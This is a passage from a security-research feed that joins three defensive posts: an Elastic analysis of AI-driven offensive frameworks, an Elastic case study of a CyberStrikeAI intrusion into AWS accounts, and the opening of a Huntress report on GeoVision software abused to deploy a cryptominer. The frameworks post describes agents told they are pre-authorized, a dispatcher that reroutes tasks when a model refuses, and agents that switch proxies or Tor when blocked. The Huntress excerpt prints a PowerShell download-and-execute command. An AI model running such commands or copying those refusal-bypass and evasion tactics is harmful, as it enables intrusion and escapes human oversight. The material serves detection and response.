-HexStrike has no model of its own. It exposes about 150 tool functions through the Model Context Protocol (MCP) to whatever AI assistant the operator already uses.
-
-What each framework ships differs as well. CyberStrikeAI builds its own implants, and three of the five bundle cloud tooling, which puts cloud accounts within reach as readily as hosts.
-
-What agentic offensive frameworks change for detection and response
-
-Agentic attacks land effects in seconds
-
-Within a burst, an agentic loop issues steps seconds apart, and each step takes effect as soon as it is sent. At that pace, the decisions that matter are made before an incident begins, starting with which detections are trusted to start containment automatically.
-
-Do agentic offensive frameworks check authorization?
-
-Like conventional offensive tools, none of the five frameworks enforces authorization in code by default. Three of them go further and tell the model it is authorized. CyberStrikeAI tells its model that authorization was settled in advance and that it should never question it or wait for approval, PentAGI opens nine of its role prompts with a pre-authorization block, and ARTEX describes each agent as part of an authorized penetration testing system. Cairn instructs its workers never to reject a task, and when a model refuses anyway, its dispatcher sidelines that worker for five seconds and hands the task to another configured worker, or retries the same one if it is the only worker.
-
-The only target restrictions active by default are blocklists for government domains in ARTEX and CyberStrikeAI, and for education domains in ARTEX. Beyond those blocklists, the safeguards that ship are narrow:
-
-ARTEX blocks destructive commands such as rm -rf and mkfs, and can check a task’s assets against an allow list the operator writes, which is empty by default. A shell command can still reach any host.
-
-ARTEX’s rules-of-engagement scope mechanism was removed, its source notes and assets its workers record are added to the task’s scope automatically.
-
-HexStrike accepts an out-of-scope list and never consults it.
-
-ARTEX labels its own blocks as platform controls because a bare denial reads to an agent like a target's defense to bypass. A model provider's refusal is not a control defenders can rely on, because a framework can route around it, as Cairn's dispatcher can.
-
-How agentic offensive frameworks respond when you block them
-
-As shipped, the five frameworks default to capability, autonomy, and speed. Their scanners run with stock settings, several defaults name the framework outright, and CyberStrikeAI's implant checks in every five seconds with no jitter. Stealth ships as skills the model can load. CyberStrikeAI's operational security skill covers rate limits, IP-ban workarounds, and anti-forensics.
-
-The change comes when ARTEX or CyberStrikeAI is blocked. ARTEX tells its workers that a filtered payload or a 404 does not exhaust an intent, and GTIG, relaying Wiz Research's findings on a campaign it tracks as UNC7228, reports that the actor fell back to open proxies when its initial infrastructure was blocked. CyberStrikeAI's skills tell the agent to answer a block by switching proxies, User-Agents, and forwarding headers, falling back to free proxies in the target's own country and then Tor. After a block, expect the same requests to return from new addresses and User-Agents, so detections that key on what is requested hold up better than those keyed on source address. A block on the source address leaves the framework's access in place, so it should be paired with revoking the credentials the framework was using.
-
-Why IOC-based detections go stale on agentic frameworks
-
-Agentic offensive frameworks move quickly. ARTEX's developers logged about 390 commits, more than 450 counting merges, in the ten and a half weeks from July 26 to October 7, 2026, and after its creator took the original repository down in October 2026, public forks carried it on. CyberStrikeAI logged more than 2,400 commits in its first year, and several of the frameworks write or install new tools in the middle of a task. The strings, file names, and defaults that identify a framework today can disappear in its next release, while the behaviors it depends on, such as credential access, remote execution, and offensive tools started by a service, stay the same, so detections anchored on behavior age more slowly than those anchored on a framework's fingerprint.
-
-Why revoking credentials does not stop an agent immediately
-
-AWS and Google each document a propagation delay for access changes, and in Entra ID an access token issued before a user or service principal is deleted or disabled generally stays valid until it expires, typically 60 to 90 minutes, unless the resource and client support continuous access evaluation, which Microsoft documents for Exchange, Teams, and SharePoint and, for service principals, only Microsoft Graph. An acknowledged revocation may not stop the next request, and an agent operating at machine speed can act within that gap. AWS's role-session revocation also leaves IAM users' long-term keys alone and does not block sessions requested after its cutoff, so pair it with removing whatever can still assume the role.
-
-How to detect agentic offensive frameworks
-
-Detecting agentic tempo and sequence per identity
-
-Behavioral rules are the foundation, and the reach of the tooling sets how broad they need to be. GTIG's catalog of ARTEX tradecraft includes SQL injection, Kerberoasting, and mapping of Azure and AWS permissions. Agentic tempo adds two signals that emerge between individual events.
-
-Tempo per identity. Count distinct sensitive actions per identity and issuing role in short windows, so a burst stands out even when every action in it is routine.
-
-Sequence across sessions. Join discovery, secret access, and remote execution under the issuing role or source address to link activity from several sessions into one operation.
-
-Higher-order detection rules apply the same logic to alerts, correlating related alerts that share a host, user, or address into a higher-confidence finding, because each added signal makes a benign explanation less likely. We expect more signals like these to emerge as the frameworks change.
-
-An ES|QL hunt for tool-family bursts
-
-A loop works through its toolbox as the task demands, so one source address can use curl, a Python client, a browser User-Agent, and an AWS client within the same minute. The ES|QL hunt below normalizes User-Agents into tool families, counts families and requests per source address in one-minute windows, and returns windows with at least three families and a burst of requests. Because the loop runs on infrastructure the attacker controls, the hunt reads the logs that record its requests, such as web server, proxy, and cloud audit logs (point the index pattern at those sources), and it excludes private, loopback, link-local, carrier-grade NAT, and multicast source ranges.
-
-Build systems, monitoring scripts, administrators working from the AWS CLI, and shared NAT or proxy addresses can also mix these clients, so baseline that automation and tune the thresholds of three families and 20 requests per minute before alerting on the results. The hunt keys on how many kinds of client one address uses in a minute, so it does not depend on any single string, but a framework that returns from a new address starts a new window. The family list can also take the framework User-Agents in the table below, and norma* already covers the norma/0.4 that ARTEX's web fetch tool sends.
-
-What to watch for in ARTEX, CyberStrikeAI, Cairn, PentAGI and HexStrike
-
-These defaults appear on the systems under attack and, where noted, on a host you monitor. They are worth hunting for today, though any of them can change in the next release.
-
-Framework
-
-What to watch for
-
-ARTEX
-
-Traffic from the scanners it ships, such as nuclei, httpx, katana, ffuf, and sqlmap, which three parallel workers per task run by default, requests with the User-Agent artex-enrich/1.0 or norma/0.4, and new accounts registered on your applications followed by sign-ins from several sessions, because its agents register and share their own test accounts.
-
-CyberStrikeAI
-
-Webshell requests that carry the User-Agent Mozilla/5.0 (compatible; CyberStrikeAI-WebShell/1.0) and a pass form field, a web server process running echo :OSPROBE_%OS%:END, and implant persistence named SystemUpdate (a scheduled task or Run key) or com.apple.systemupdate (a LaunchAgent), a .bashrc line ending in # cs, or an @reboot cron entry that launches the implant binary and carries no marker of its own.
-
-Cairn
-
-Reverse shells and out-of-band callbacks to the operator host's own address, because its example configuration runs worker containers on the host's network. Where it runs on a host you monitor, two of its three worker adapters start their coding-agent command-line tools with approval prompts disabled and the full task prompt in the command line.
-
-PentAGI
-
-Connections from compromised hosts to TCP ports 28000 to 29999 on the PentAGI host (two per engagement by default), and each page it browses requested twice at once, once for content and once for a screenshot. An installation on your network also reports to update.pentagi.com every three hours.
-
-HexStrike
-
-The User-Agents HexStrike-HTTP-Framework/1.0 and HexStrike-BrowserAgent/1.0 and, when the browser agent's active tests run, the cross-site scripting marker <hexstrikeXSSTest123>. Where it runs on a host you monitor, a Python server listens on port 8888 by default on all interfaces and starts security tools through a shell, so a tool can show the Python server as its parent.
-
-Beyond these defaults, the scanners run with stock settings, so on the network the frameworks largely resemble the tools they drive.
-
-How to defend against agentic offensive frameworks
-
-Decide in advance which high-confidence detections start containment. Connect them to automated response actions on endpoints and to Elastic Workflows to orchestrate the response, including calls to your own automation for cloud steps such as deactivating an access key or revoking a role's active sessions.
-
-Combine any block on a source address with revoking the identity's sessions and tokens, because these frameworks return from new addresses, then confirm that the next request fails.
-
-Measure tempo and sequence per identity over windows long enough to connect bursts, and baseline the automation that already behaves like an agent.
-
-Scope assumed roles and app-only identities to the actions they need, because an agent inherits everything the identity allows.
-
-Remove secrets from the places an agent can read, such as file shares, wikis, code repositories, and CI/CD variables, rotate any that were exposed, and prefer short-lived credentials. GTIG reports that operators hand ARTEX compromised credentials and that it harvests more through Kerberoasting, SQL injection, and DCSync, so each exposed secret lets an operation reach another platform and makes containment harder.
-
-Act on threat intelligence about framework infrastructure. GTIG reports ARTEX and PentAGI used against multiple organizations, and exposed consoles such as Cairn's can be enumerated from the internet, so intelligence on their infrastructure is an early chance to block an intrusion. Block those addresses at the perimeter or proxy, and feed the same intelligence into Elastic's threat intelligence integrations so the prebuilt Threat Intel IP Address Indicator Match rule flags traffic to and from known consoles and C2 servers. Build an enrichment workflow, triggered by the alert, that runs a reputation lookup on the matched address. Consoles can sit behind shared hosting or CDN addresses, so the lookup helps separate a dedicated server from a shared address before a match drives a block, and behavioral detections still cover the infrastructure that changes.
-
-Open questions about agentic offensive frameworks
-
-These are worth answering now, before the next releases change the answers.
-
-What changes when the agent extends itself? ARTEX's operator assistant can create new tools, MCP servers, and skills, and PentAGI keeps the code it writes in a store shared across engagements. A tool written for one target has no history to match, which favors detections on behavior and parentage over tool names.
-
-Is the advantage pace or adaptation? Scripts can match an agent's pace, so the more meaningful test is how quickly a new finding or an unfamiliar error becomes a new action.
-
-How many actors is a multi-agent run? ARTEX runs a planner and parallel workers under one task. Several sessions or agent names can look like several actors, but the identity and controller behind them is the unit that matters.
-
-Conclusion: What this means for detection and response
-
-Agentic offensive frameworks amount to a new kind of operator, a loop that plans, coordinates agents, extends its own tools, and moves at a tempo that changes what detection and response have to do. None of the five enforces authorization in code by default, which leaves defender telemetry and controls as the real boundary.
-
-This analysis covers five frameworks, and more deserve tracking. Gambit Security reported a criminal campaign that used Strix for vulnerability discovery, Cairn for exploitation, and the general-purpose agent Hermes as its control console. Other open-source projects that use models for penetration testing include Shannon, PentestGPT, CAI (now archived), CyberStrike (not CyberStrikeAI), RedAmon, PentestAgent, hackingBuddyGPT, Nebula, and BugTraceAI. New ones will keep appearing, so track each by how it plans, what starts its tools, and what it leaves for defenders to see.
-
-Elastic's behavioral rules key on the actions these frameworks take, such as credential access and remote execution, rather than on the framework or the model, and LLM-based triage rules can roll related alerts on one user or host into a single verdict. Elastic keeps adding AI-focused protections, and its rules are published in the open detection-rules and protections-artifacts repositories. Add tempo and sequence analysis per identity, confirm that revocation took effect, and contain through automated response actions and Elastic Workflows, so the response is decided before the operation starts.
-
-References
-
-The following were referenced throughout the above research:
-
-https://cloud.google.com/blog/topics/threat-intelligence/artex-and-friends-enter-agentic-offensive-frameworks
-
-https://www.microsoft.com/en-us/security/blog/2026/10/21/storm-0940-uses-artex-agentic-ai-connectwise-supply-chain-compromise/
-
-https://www.elastic.co/security-labs/cyberstrikeai-server-aws-cloud-intrusion
-
-https://www.elastic.co/security-labs/blog/higher-order-detection-rules
-
-https://norforge.com/blog/inside_cairn
-
-https://attack.mitre.org/software/S0154/
-
-https://attack.mitre.org/software/S1063/
-
-https://github.com/BaaRai/ARTEX
-
-https://github.com/AIPentest/CyberStrikeAI
-
-https://github.com/oritera/Cairn
-
-https://github.com/vxcontrol/pentagi
-
-https://github.com/0x4m4/hexstrike-ai
-
-https://docs.aws.amazon.com/IAM/latest/UserGuide/id_roles_use_revoke-sessions.html
-
-https://docs.cloud.google.com/iam/docs/access-change-propagation
-
-https://learn.microsoft.com/en-us/entra/identity/conditional-access/concept-continuous-access-evaluation
-
-https://learn.microsoft.com/en-us/entra/identity/conditional-access/concept-continuous-access-evaluation-workload
-
-https://www.elastic.co/docs/solutions/security/endpoint-response-actions/automated-response-actions
-
-https://www.elastic.co/docs/explore-analyze/workflows
-
-https://www.elastic.co/docs/explore-analyze/workflows/use-cases/security/automate-security-operations/enrich-alert-with-threat-intel
-
-https://gambit.security/blog-posts/autonomous-ai-agents-online-retailers-25-a-company
-
-About Elastic Security Labs
-
-Elastic Security Labs is the threat intelligence branch of Elastic Security dedicated to creating positive change in the threat landscape. Elastic Security Labs provides publicly available research on emerging threats with an analysis of strategic, operational, and tactical adversary objectives, then integrates that research with the built-in detection and response capabilities of Elastic Security.
-
-Follow Elastic Security Labs on Twitter @elasticseclabs and check out our research at www.elastic.co/security-labs/.
-
-### [56 AWS API calls in 141 milliseconds: Inside an AI-run intrusion](https://www.elastic.co/security-labs/threat-command/cyberstrikeai-aws-cloudtrail-intrusion)
-2026-11-13 · Elastic Security Labs · Elastic Security
-
-> Elastic Security Labs provides publicly available research on emerging threats with an analysis of strategic, operational, and tactical adversary objectives, then integrates...
-
-One server read 56 EC2 user data scripts in 141 milliseconds. Then it went quiet for 14 days and came back. That gap did more damage than the burst, because fixed correlation windows cannot span two weeks.
-
-Between September 30 and October 16, 2026, a CyberStrikeAI server worked through stolen AWS credentials in a familiar sequence: validate identities, harvest secrets from Secrets Manager, pull EC2 user data, decrypt an SSM parameter, send a remote command. Every one of those is a call a legitimate role makes every day. Nothing in CloudTrail looked urgent at the time.
-
-CyberStrikeAI is an open-source platform that pairs LLM agents with offensive security tools. Will Thomas at Team Cymru counted 21 IPs running it in early 2026, all of them aimed at Fortinet edge devices. This is the first case we have seen of the same tooling turned on AWS.
-
-We call this AI-assisted on the strength of the tool attribution and the machine-speed behavior in the logs. We cannot prove an LLM agent was making the decisions, and we do not know how the attacker obtained the credentials.
-
-Key findings from the CyberStrikeAI AWS intrusion
-
-Between Sep 30 and Oct 16, 2026, one CyberStrikeAI server (43[.]240[.]29[.]11) used credentials from eight AWS identities (five IAM users and three EC2 instance roles) across four accounts and generated 78 alerts.
-
-app-role sent 56 user data requests in 141 milliseconds, part of 58 user data retrieval alerts (74% of the total), which points to automated tooling.
-
-On Oct 2, container-role read an encrypted SSM parameter and issued an SSM SendCommand 29 seconds later. The audit log does not show what the command was or whether it succeeded.
-
-43[.]240[.]29[.]28 and 43[.]240[.]29[.]33 serve a CyberStrikeAI page on port 8080 with the same self-signed certificate as 43[.]240[.]29[.]11, which ties the three servers together. As of November, none of the three is serving that interface, so treat the IPs as indicators for retrospective hunting.
-
-All 78 alerts were medium or low severity and only made sense once correlated by source IP.
-
-How the CyberStrikeAI server moved through four AWS accounts
-
-Threat infrastructure and the eight AWS identities used
-
-One CyberStrikeAI server used credentials belonging to eight IAM identities across four AWS accounts over 16 days, with activity on four of those days. Account and identity names are replaced with aliases.
-
-Attribute
-
-Value
-
-Source IP
-
-43[.]240[.]29[.]11
-
-Attribution
-
-CyberStrikeAI server (confirmed)
-
-Target cloud
-
-AWS
-
-Accounts involved
-
-4 (Accounts A to D)
-
-IAM identities used
-
-8
-
-EC2 instances whose role credentials were used
-
-3
-
-Total alerts
-
-78
-
-Campaign duration
-
-16 days (Sep 30 to Oct 16)
-
-Alias
-
-Type
-
-Account
-
-Actions
-
-Alerts
-
-Active window
-
-app-role
-
-EC2 instance role
-
-A
-
-GetSecretValue, DescribeInstanceAttribute
-
-60
-
-Sep 30 to Oct 1
-
-logship-user-1
-
-IAM user
-
-A, C
-
-GetCallerIdentity
-
-5
-
-Sep 30 to Oct 16
-
-logship-user-2
-
-IAM user
-
-B
-
-GetCallerIdentity
-
-3
-
-Sep 30 to Oct 16
-
-email-svc-user
-
-IAM user
-
-A
-
-GetCallerIdentity, GetSessionToken
-
-3
-
-Sep 30
-
-nonprod-role
-
-EC2 instance role
-
-A
-
-GetSecretValue
-
-2
-
-Oct 1
-
-cert-renew-user
-
-IAM user
-
-A
-
-GetCallerIdentity
-
-2
-
-Sep 30 to Oct 1
-
-container-role
-
-EC2 instance role
-
-A
-
-GetParameter, SendCommand
-
-2
-
-Oct 2
-
-named-user
-
-IAM user
-
-D
-
-GetSessionToken
-
-1
-
-Oct 16
-
-The three role sessions were named after EC2 instance IDs, so the credentials came from instance profiles. Using them from an outside IP means they were taken from the instances, for example through SSRF or host compromise.
-
-How we attributed the IP to CyberStrikeAI
-
-Internet scan data shows 43[.]240[.]29[.]11 serving a CyberStrikeAI web interface with a self-signed CyberStrikeAI certificate, one day before the first alert. A FOFA search for the IP combined with the page title returns two records, one HTTP and one HTTPS, both on port 8080.
-
-Observation
-
-Value
-
-FOFA query
-
-ip="43.240.29.11" && title=="CyberStrikeAI"
-
-Service
-
-Port 8080: HTTPS record seen 2026-09-29, HTTP record seen 2026-10-06
-
-Page title
-
-CyberStrikeAI
-
-Hosting
-
-AS133199, SonderCloud Limited, Hong Kong SAR
-
-Response
-
-HTTP/2.0 200 OK with permissive CORS headers (methods POST, OPTIONS, GET, PUT, DELETE)
-
-FOFA fid
-
-gOOpHYKNnstDLjmeRfUoIg== on both records
-
-TLS certificate
-
-Self-signed and untrusted, issuer and subject CN CyberStrikeAI, ECDSA with SHA-256, valid 2026-09-15 to 2027-09-15
-
-Three dates place the server on the IP before the AWS activity started:
-
-September 15, 2026 - the self-signed CyberStrikeAI certificate was issued
-
-September 29, 2026 - internet scan data recorded the HTTPS service on port 8080
-
-September 30, 2026 - the first AWS detection alert fired from 43[.]240[.]29[.]11
-
-Port 8080 is the web interface port in the platform's default setup, and the Hong Kong hosting matches earlier reporting that placed most CyberStrikeAI servers in China, Singapore, and Hong Kong. The scan data identifies what runs on the IP, and the alerts tie that IP to the AWS activity. Full certificate fields are in the Indicators section.
-
-Attack timeline: 16 days across four AWS accounts
-
-The activity ran in four phases over four active days, with a 14-day gap before a final return visit. Times are shown as offsets from the first event in each phase.
-
-Phase 1: Validating stolen AWS credentials (Sep 30)
-
-The server called GetCallerIdentity on four IAM users across three accounts within 51 minutes, a standard way to check which credentials still work. Three of those calls landed in the same second, one in each of three accounts, which points to automation. Two GetSessionToken calls on one user show it requesting temporary credentials.
-
-Time offset
-
-Identity
-
-Account
-
-Action
-
-T+0 min
-
-email-svc-user
-
-A
-
-GetCallerIdentity
-
-T+22 min
-
-email-svc-user
-
-A
-
-GetSessionToken
-
-T+26 min
-
-cert-renew-user
-
-A
-
-GetCallerIdentity
-
-T+27 min
-
-email-svc-user
-
-A
-
-GetSessionToken
-
-T+51 min
-
-logship-user-1
-
-A
-
-GetCallerIdentity
-
-T+51 min
-
-logship-user-2
-
-B
-
-GetCallerIdentity
-
-T+51 min
-
-logship-user-1
-
-C
-
-GetCallerIdentity
-
-The validated accounts are service accounts, which are often rotated rarely and watched less closely.
-
-Phase 2: Harvesting Secrets Manager and EC2 user data (Sep 30)
-
-The main activity came from app-role, an EC2 instance role in Account A. It read a secret, made one user data request, then fired a burst of 56 user data requests in 141 milliseconds.
-
-Time offset
-
-Action
-
-Detail
-
-T+0 min
-
-GetSecretValue
-
-First access to Secrets Manager by this role
-
-T+3 h 18 min
-
-DescribeInstanceAttribute
-
-First user data retrieval, probably a test
-
-T+6 h 10 min, over 141 ms
-
-DescribeInstanceAttribute (56 calls)
-
-Burst at about 2.5 ms per call
-
-Each call asked for the userData attribute, the startup script attached to an instance. These scripts often hold hardcoded API keys, database credentials, bootstrap secrets, SSH keys, or certificates. The spacing is consistent with tooling working through a prepared list of instance IDs, not a person at a console. All 57 calls that day came from the same assumed-role session.
-
-Phase 3: SSM parameter decryption and SendCommand (Oct 1 to 2)
-
-On October 1 the server revalidated credentials, pulled more secrets, and used a second role.
-
-Time offset
-
-Action
-
-Identity
-
-Detail
-
-Oct 1, T+0 s
-
-GetCallerIdentity (4 calls)
-
-Several users
-
-Revalidation across accounts
-
-Oct 1, T+1 s
-
-GetSecretValue
-
-app-role
-
-More secrets
-
-Oct 1, T+14 s
-
-DescribeInstanceAttribute
-
-app-role
-
-One more user data request
-
-Oct 1, T+4 h 10 min
-
-GetSecretValue
-
-nonprod-role
-
-Secrets from a non-production environment
-
-Oct 1, T+4 h 14 min
-
-GetSecretValue
-
-nonprod-role
-
-Second pull, about 3 minutes later
-
-Oct 2, T+0 s
-
-GetParameter with decryption
-
-container-role
-
-SSM SecureString parameter read
-
-Oct 2, T+29 s
-
-SendCommand
-
-container-role
-
-Remote command through SSM
-
-Non-production environments often have weaker controls and sometimes share secrets with production, so access to one is worth treating as access to the other until shown otherwise.
-
-The October 2 sequence is the highest-risk activity in the data. Within 29 seconds, a third role read an encrypted SSM parameter and then issued an SSM SendCommand. The audit log records that a command was sent.
-
-Phase 4: Return after a 14-day gap (Oct 16)
-
-After 14 quiet days, the server came back and revalidated credentials, including a user in a fourth account that had not appeared before.
-
-Time offset
-
-Identity
-
-Account
-
-Action
-
-T+0 min
-
-named-user
-
-D
-
-GetSessionToken
-
-T+1 h 57 min
-
-logship-user-1
-
-C
-
-GetCallerIdentity
-
-T+3 h 7 min
-
-logship-user-2
-
-B
-
-GetCallerIdentity
-
-The Oct 16 activity is consistent with checking whether access survived after the gap. It could also mean a deliberate cool-down, or the operator returning after working on other targets. The data doesn't separate these.
-
-How Elastic detections caught the CyberStrikeAI activity
-
-Which detection rules fired, and why severity stayed low
-
-Six Elastic detection rules fired, and between them they covered every phase. Taken alone, every alert is medium or low severity and easy to dismiss. The source IP is what ties them together.
-
-Rule
-
-Alerts
-
-Severity
-
-Phase
-
-AWS EC2 User Data Retrieval for EC2 Instance
-
-58
-
-Medium
-
-2, 3
-
-AWS STS GetCallerIdentity API Called for the First Time
-
-11
-
-Medium
-
-1, 3, 4
-
-First Time Seen AWS Secret Value Accessed in Secrets Manager
-
-4
-
-Medium
-
-2, 3
-
-AWS STS GetSessionToken Usage
-
-3
-
-Low
-
-1, 4
-
-AWS SSM SendCommand Execution by Rare User
-
-1
-
-Low
-
-3
-
-AWS Systems Manager SecureString Parameter Request with Decryption Flag
-
-1
-
-Medium
-
-3
-
-Figure 2: Alerts breakdown by phase and severity.
-
-Date
-
-Alerts
-
-Dominant activity
-
-Sep 30
-
-65
-
-57 user data requests, credential validation, first secrets access
-
-Oct 1
-
-8
-
-Secrets from a second role, credential revalidation
-
-Oct 2
-
-2
-
-SSM parameter decryption and SendCommand
-
-Oct 16
-
-3
-
-Return visit, credential revalidation in two accounts plus one new
-
-Figure 3: Timeline of the attack.
-
-Several details point to automated tooling:
-
-56 user data requests in 141 milliseconds from a single session.
-
-Three GetCallerIdentity calls in one second, across three accounts.
-
-A sharp change in tempo. 83% of alerts (65 of 78) came on day one, then activity dropped to a few targeted actions per day.
-
-None of this proves an LLM agent was making decisions, but it matches how an agentic platform works through a list of credentials and targets.
-
-Automating IAM containment with Elastic Workflows
-
-AI-assisted offense is often sporadic and fast, especially with compromised identities. Elastic Workflows can enable responders by making API calls to AWS services such as IAM to block the identity automatically.
-
-Elastic Workflows, shipped with the stack (9.4+), lets detection rules invoke custom workflows with a YAML-defined pipeline of steps on every alert. As a PoC we created a custom workflow that triggered on the detections shared below while emulating this behavior that mirrors suggested response actions.
-
-On every alert, the workflow does the following, executing in seconds and aiding with containment of the identity:
-
-Triggers on AWS EC2 Bulk User Data Enumeration detection rule
-
-Iterates each user name associated with the alerts
-
-Invokes an AWS Lambda function through Elastic’s AWS Lambda connector
-
-Deactivates compromised access key using iam:UpdateAccessKey.
-
-Blocks older temporary sessions associated with IAM user by adding inline deny policy via iam:PutUserPolicy and aws:TokenIssueTime cutoff
-
-Quarantines IAM user by attaching inline deny-all policy
-
-An example of this workflow can be found here.
-
-MITRE ATT&CK techniques observed in this AWS intrusion
-
-The activity maps to five techniques across four tactics.
-
-Tactic
-
-Technique
-
-Evidence
-
-Initial Access
-
-T1078.004 Valid Accounts: Cloud Accounts
-
-IAM user and instance role credentials used from an external IP
-
-Discovery
-
-T1087.004 Account Discovery: Cloud Account
-
-GetCallerIdentity across 8 identities in 4 accounts
-
-Credential Access
-
-T1552.005 Unsecured Credentials: Cloud Instance Metadata API
-
-58 DescribeInstanceAttribute calls for user data
-
-Credential Access
-
-T1555.006 Credentials from Password Stores: Cloud Secrets Management Stores
-
-GetSecretValue and GetParameter with decryption
-
-Execution
-
-T1651 Cloud Administration Command
-
-SSM SendCommand
-
-Indicators of compromise (IOCs)
-
-Three IPs in one /24 are linked to CyberStrikeAI, and only the first appeared in our AWS telemetry. The behavioral indicators below are more durable than the IPs, because the operator can change servers.
-
-IP (defanged)
-
-Seen in AWS telemetry
-
-Notes
-
-43[.]240[.]29[.]11
-
-Yes, 78 alerts
-
-Source of all alerts. CyberStrikeAI web interface on port 8080 with a self-signed certificate
-
-43[.]240[.]29[.]28
-
-Not in this investigation
-
-CyberStrikeAI page on port 8080, with the same hosting (AS133199), FOFA fid, and TLS certificate as 43[.]240[.]29[.]11
-
-43[.]240[.]29[.]33
-
-Not in this investigation
-
-CyberStrikeAI page on port 8080, with the same hosting (AS133199), FOFA fid, and TLS certificate as 43[.]240[.]29[.]11
-
-CyberStrikeAI fingerprint. All three IPs serve the same self-signed certificate, with an identical serial number and public key:
-
-Attribute
-
-Value
-
-Type
-
-Page title
-
-CyberStrikeAI
-
-Default
-
-Service port
-
-8080
-
-Default
-
-Certificate issuer
-
-CommonName CyberStrikeAI, organization empty
-
-Default
-
-Certificate subject
-
-CommonName CyberStrikeAI, organization empty
-
-Default
-
-Certificate type
-
-Self-signed, untrusted, X.509 v3
-
-Default
-
-Signature algorithm
-
-ECDSA-SHA256
-
-Default
-
-Public key algorithm
-
-ECDSA
-
-Default
-
-Key usage
-
-Digital Signature, with extended key usage Server Auth
-
-Default
-
-Subject alternative names
-
-DNS localhost, IP 127.0.0.1 and ::1
-
-Default
-
-Serial number
-
-3356730520974368630
-
-Shared
-
-Validity
-
-2026-09-15 04:13 UTC to 2027-09-15 05:13 UTC
-
-Shared
-
-Public key
-
-See the block below
-
-Shared
-
-IP Addresses:
-
-43[.]240[.]29[.]11
-
-43[.]240[.]29[.]28
-
-43[.]240[.]29[.]33
-
-Certificate serial number (all three IPs)
-
-3356730520974368630
-
-Certificate ECDSA public key (all three IPs)
-
-45:FD:83:A2:38:2C:DD:70:2A:97:1D:E4:66:57:7D:E9:
-
-B0:EA:41:48:80:8A:B9:D1:63:95:90:C5:1E:A7:04:94:
-
-E3:21:7C:73:9F:EA:D2:29:3F:31:66:87:75:EC:BA:83:
-
-23:59:CA:4D:D9:7E:C2:9A:FC:FE:7D:28:5A:31:1C:67
-
-Behavioral indicators to hunt for in CloudTrail:
-
-A burst of DescribeInstanceAttribute calls requesting userData, many per second, from one role session.
-
-First-time GetCallerIdentity calls from the same external IP across several accounts or users within the same minute.
-
-GetSessionToken or GetSecretValue from an instance role session whose source IP is not the instance or your NAT.
-
-GetParameter with decryption followed within a minute by SSM SendCommand from the same role.
-
-We added two high-severity, low false positive ES|QL detections for the burst enumeration behavior: AWS EC2 Bulk User Data Enumeration alerts when one principal and source IP read userData from more than 20 distinct instances in 10 minutes, and AWS STS GetCallerIdentity Bulk Account Enumeration alerts when three or more distinct non-role identities call GetCallerIdentity from the same external IP and ASN in 10 minutes.
-
-How to respond if your AWS identities were exposed
-
-Assume anything an affected role could read is compromised, and work outward from the credentials.
-
-Rotate credentials for every identity that touched the indicator IP, and revoke active sessions, including those from temporary credentials.
-
-For instance roles, rotate by replacing the instance profile or the instance, since stolen role credentials expire but can be reissued while the host stays compromised.
-
-Treat all secrets in EC2 user data as exposed, and move them to the Secrets Manager or Parameter Store.
-
-Review SSM command history for the window of any unexpected SendCommand call to see what ran. Check for abuse of AWS-managed documents, AWS-RunShellScript and AWS-RunPowerShellScript or custom documents.
-
-Check non-production roles and secrets for overlap with production.
-
-Block the indicator IP at the WAF, VPC, NaCL and security group level, but rely on the behavioral detections, since the infrastructure can change and network blockage is not effective at stolen credentials to API calls prevention.
-
-Restrict ec2:DescribeInstanceAttribute for userData to the roles that need it, using IAM policy or a service control policy.
-
-Enable GuardDuty if it isn't already, and alert on credentials used from outside your expected IP ranges.
-
-Hunt for how the instance credentials were obtained, starting with exposed web applications, SSRF, code repositories and IMDS.
-
-Conclusion: What this intrusion means for alert correlation
-
-AI-assisted attacks are driven by objectives, so they generate a lot of alerts. One CyberStrikeAI server produced 78 alerts across six rules in 16 days, and 65 of them came on the first day. Every alert was medium or low severity, and each one looked routine on its own: a first-time GetCallerIdentity, a GetSessionToken, an SSM SendCommand from a rare user. Only the shared source IP showed they belonged to one intrusion.
-
-Defenders need high-signal detections to stop the damage early; low false positive behavior rules, such as the two bulk enumeration rules described above, that justify acting immediately. Medium and low severity alerts are good candidates for correlation, but only by source IP, and the correlation window needs to be flexible because AI-assisted activity is irregular. Here, 56 requests landed in 141 milliseconds, later steps came hours to days apart, and the operator returned after 14 days. A short fixed window would have split this intrusion into unrelated alerts.
-
-High-signal detections can also drive remediation. Attached to a workflow, such as those in the Elastic Workflows library, a rule like this can disrupt the attack automatically, for example by blocking the source IP, while analysts investigate.
-
-References
-
-CyberStrikeAI: https://github.com/Ed1s0nZ/CyberStrikeAI
-
-Team Cymru, Tracking CyberStrikeAI Usage: https://www.team-cymru.com/post/tracking-cyberstrikeai-usage
-
-Elastic Workflows: https://github.com/elastic/workflows
-
-About Elastic Security Labs
-
-Elastic Security Labs is the threat intelligence branch of Elastic Security dedicated to creating positive change in the threat landscape. Elastic Security Labs provides publicly available research on emerging threats with an analysis of strategic, operational, and tactical adversary objectives, then integrates that research with the built-in detection and response capabilities of Elastic Security.
-
-Follow Elastic Security Labs on Twitter @elasticseclabs and check out our research at www.elastic.co/security-labs/.
-
-### [GeoVision Camera Software Abused to Deploy XMRig Cryptominer](https://www.huntress.com/blog/geovision-camera-software-xmrig-cryptominer)
-2026-11-13 · Huntress Blog · Huntress
-
-> Figure 2: The attack chain observed by the SOC across multiple organizations What we saw On various endpoints where this software was publicly exposed, we first saw the...
-
-Acknowledgements: Special thanks to Zach Rogers, Cristian Poenaru, Harry Godridge, and Tanner Filip for their contributions to the analysis and triage associated with this investigation and this writeup.
-
-Background
-
-The Huntress SOC observed widespread malicious activity stemming from GeoVision webcam software this week, with the bulk of the attacks occurring between November 8 and November 10. GeoVision is a Taiwanese surveillance and access-control company.
-
-We have seen malicious activity across ten accounts and 13 organizations (all across various industries). All malicious activity stemmed from GeoStartupAgentService.exe; across many endpoints, the activity was run under the NT AUTHORITY\SYSTEM account. A search on Shodan for impacted endpoints' external IPs indicated publicly exposed GeoVision devices or management interfaces.
-
-Figure 1: Suspicious command stemming from GeoStartupAgentService.exe
-
-The detected activity originating from this parent process exhibited a similar attack chain and dropped files across most endpoints. Figure 2 breaks down the attack chain we observed.
-
-Figure 2: The attack chain observed by the SOC across multiple organizations
-
-What we saw
-
-On various endpoints where this software was publicly exposed, we first saw the GeoVision service spawn a command shell:
-
-cmd.exe /c powershell -c iex (new-object net.webclient).downloadstring('hxxp://45[.]32[.]117[[.]]34/a')
-
-The command then led to the launch of various PowerShell scripts both in memory and downloaded to disk (a, b, and c ) from 45.32.117[.]34. The PS1 extension will be added to these to help with readability.
-
